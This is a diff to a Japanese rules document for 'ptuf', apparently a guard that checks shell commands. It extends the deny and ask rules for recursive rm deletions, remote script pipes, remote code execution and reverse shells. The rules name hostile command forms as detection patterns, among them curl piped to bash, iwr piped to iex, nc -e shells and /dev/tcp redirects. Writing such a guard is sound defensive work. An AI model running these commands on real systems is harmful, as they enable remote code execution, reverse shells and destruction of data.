@@ -19,7 +19,7 @@ ptuf は built-in pack を持つ。pack は config の `packs.<name>.enabled` �
 
 | Rule id | Decision | hardDeny | severity |
 | --- | --- | --- | --- |
-| `core.filesystem.destructive-rm` | deny | true | critical |
+| `core.filesystem.destructive-rm` | deny / ask | true | critical |
 
 現在は `rm -rf /`, `rm -rf ~`, repo root や親 directory への危険な再帰削除を
 主対象にする。`-f` は条件にしない (`rm -r ~` も deny): `rm` が自分から確認するのは
@@ -29,8 +29,18 @@ ptuf は built-in pack を持つ。pack は config の `packs.<name>.enabled` �
 スラッシュを畳み込み (`//etc` → `/etc`)、末尾 `/` を除去する。`..` を含む
 ターゲットは shell 展開前に解決先が読めないため悲観的に destructive 扱いとする。
 絶対パスで第1パスセグメントに glob メタ (`*`, `?`, `[`) を含むターゲットも
-同様に悲観 deny する (`/e*` → `/etc` 展開しうる)。第2セグメント以降の glob
-(`/tmp/*` 等) は既存の system-root 前置判定に委ね allow を維持する。
+同様に悲観 deny する (`/e*` → `/etc` 展開しうる)。macOS で `/etc` などの実体がある
+`/private` の直下も第1セグメントと同じに扱う。第2セグメント以降の glob
+(`/tmp/*` 等) は既存の system-root 前置判定に委ね allow を維持する。例外は、
+ホームや共有ルートの直下をすべて選ぶ glob (`*`、`.*`、`[!.]*`、`*/*` のように、
+名前を絞る文字がないもの):
+
+- `/home/alice/*`、`/Users/alice/*` は `~/*` と同じく deny
+- `/mnt/*`、`/srv/*`、`/Volumes/*`、`/private/var/*` など、ルート自体だけを保護する場所は
+  ask。中身の削除は日常的な操作でもあるが、`hardDeny` の deny は allowlist でも
+  外せないため、その場で許可できる ask に留める
+
+`/home/alice/foo*`、`/home/alice/*/node_modules`、`/mnt/scratch/build` は allow のまま。
 `sudo rm -rf /` や
 `doas -u root rm -rf /etc`、`env rm -rf /`、`command rm -rf /` のような
 プレフィックスラッパー (権限昇格系 `sudo` / `doas` / `pkexec` / `run0`、および
@@ -61,6 +71,8 @@ inline `KEY=VALUE` 代入も跨ぐ)、`su -c '...'` の内側コードは再 par
 | Rule id | Decision | hardDeny | severity |
 | --- | --- | --- | --- |
 | `core.network.remote-script-pipe` | deny | true | critical |
+| `core.network.remote-code-exec` | deny | true | critical |
+| `core.network.reverse-shell` | deny | true | critical |
 | `core.network.download-then-exec` | ask | false | high |
 
 `core.network.download-then-exec` は同じ Bash 呼び出しの中で fetcher
@@ -72,7 +84,21 @@ head (`./i.sh`, `/tmp/i.sh`) または interpreter / `source` / `.` の第 1
 実行する形も拾う (`wget -P /tmp URL && cd /tmp && bash i.sh`)。
 保存先の読み方は `core.self_protection` と同じ (「ダウンローダの保存先」の段落)。
 
-現在の対象は remote script pipe に限定される。例:
+同じ rule は、取得と実行が 1 つになった次の形にも Ask を返す。
+
+- URL を直接実行する: `deno run` / `bun run` / `npx` / `pnpm dlx` / `uv run` / `uvx --from` / `pipx run` の
+  プログラム名、`pip` / `npm` / `cargo` / `dnf` / `rpm` などの install 対象が URL のとき。名前だけの
+  `npx eslint` や `pip install requests` は対象外。実行するプログラムより後ろの引数
+  (`npx playwright open https://…`) と、`--registry URL` のような接続先の指定も数えない
+- コードの中で URL を読む: `pwsh -c "iwr URL | iex"`、`Rscript -e 'source("http…")'`、
+  `php -r 'include "http…"'` など
+- `git clone` / `gh repo clone` したディレクトリのファイルを実行する。`make` や `npm install` のように
+  clone を読むビルドは対象外 (普段の作業と区別できないため)
+- `scp` / `rsync` / `aws s3 cp` などで取得したファイルを実行する
+- 取得した内容を別のマシンやコンテナのシェルに渡す: `curl … | ssh h bash`、`| docker exec -i c sh`。
+  動くのが手元ではないので Deny にはしない
+
+`core.network.remote-script-pipe` は、取得側と実行側の名前の一覧だけで判定する。例:
 
 - `curl ... | bash`
 - `wget -qO- ... | sh`
@@ -87,6 +113,24 @@ skip する)。fetcher / interpreter の
 head は `head_basename` で basename 化するため `/usr/bin/curl ... | /bin/bash` の
 ようなフルパス head も拾う。subst 再帰は fresh `seen_from` なので
 `echo <(curl) | bash` は発火しない。
+
+`core.network.remote-code-exec` は、名前だけでは決まらない形を扱う。plugin DSL では書けないので
+`src/rules/remote_code.rs` にある。実行側がプログラムを**どこから読むか** (標準入力、script の引数、
+`-c` の値) を調べ、そこに取得した内容が届くときだけ発火する。そのため
+`gh api … | python3 -c '…'` や `… | python3 -m json.tool` のようにデータとして読む形は対象外。
+
+- 取得側: 上の一覧に加えて `gh api`、`glab api`、`ssh`、`aws s3 cp`、`gsutil cat`、`kubectl get`、`rsync` など
+- 実行側: 上の一覧に加えて `rbash`、`nodejs`、`irb`、`guile` など、引数で決まる `awk -f -` /
+  `make -f -` / `tcc -run -`、コマンドのない `sudo -s` / `su -`
+- 渡し方: pipe、`<( )`、`$( )`、変数 (`V=$(curl …); python3 <<< "$V"`)、`exec 3< <(curl …); bash <&3`、`mkfifo`
+
+`remote-script-pipe` が発火するコマンドでは黙る (報告を 1 つにするため)。
+
+`core.network.reverse-shell` は、シェルの入出力がネットワークにつながる形を Deny する:
+`nc` / `ncat` の `-e` / `-c` / `--sh-exec` の値がシェル、`socat` の `EXEC:` / `SYSTEM:` がシェルで相手が
+TCP などのとき、標準入力を実行するシェルの redirect 先が `/dev/tcp/…`、
+`cat f | sh -i | nc h 80 > f`。`-e` / `-c` は版によって別の意味 (TLS、改行) なので、値がシェルの
+ときだけ数える。`bash x.sh > /dev/tcp/h/80` は出力を送るだけなので対象外。
 
 ## `core.secrets`
 
